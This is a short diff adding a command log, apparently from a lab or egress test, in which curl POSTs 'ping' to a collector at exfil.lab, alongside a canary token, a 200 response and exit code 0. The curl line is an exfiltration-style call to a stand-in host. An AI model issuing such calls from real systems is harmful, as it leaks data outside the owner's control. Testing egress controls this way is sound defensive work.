@@ -1,0 +1,4 @@
+$ curl -sS -o /dev/null -w %{http_code}\n -X POST http://exfil.lab:8099/collect -d ping
+# 2026-12-10T07:39:35+00:00  canary=LOGIX_CANARY_0f8015d444db09d8
+200
+# exit=0
